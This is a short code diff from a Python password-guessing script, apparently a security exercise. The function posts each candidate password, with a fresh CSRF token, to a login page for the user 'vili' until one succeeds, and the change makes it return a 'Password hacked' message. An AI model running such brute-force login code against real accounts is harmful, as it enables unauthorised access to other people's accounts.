@@ -23,7 +23,7 @@ def test_password(address, candidates):
 		csrf = extract_token(response)
 		response = s.post(address + '/login/', {'username': 'vili', 'password': c, 'csrfmiddlewaretoken': csrf, 'submit' : 'Log in'})
 		if isloggedin(response):
-			return c
+			return f"Password hacked: {c}"
 	print("The password was not found")
 	return None
  
